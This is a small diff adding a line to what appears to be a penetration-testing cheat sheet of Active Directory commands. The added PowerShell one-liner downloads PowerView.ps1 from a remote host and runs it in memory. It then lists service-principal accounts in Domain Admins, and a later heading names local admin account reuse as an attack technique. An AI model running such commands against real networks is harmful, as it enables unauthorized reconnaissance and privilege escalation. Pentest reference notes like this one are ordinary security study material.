@@ -1,5 +1,7 @@
 Commands , Cheat-sheets, Techniques, and Baselines stuff  
 
+**Privileged Service Account Query **  
+IEX (New-Object Net.WebClient).DownloadString("http://10.0.0.0:8000/PowerView.ps1"); $m = Get-DomainUser -SPN | ?{$_.memberof -match 'Domain Admins'} ; 
 
 **Attack/Exploit/Technique**   
 Local Admin Account Reuse  
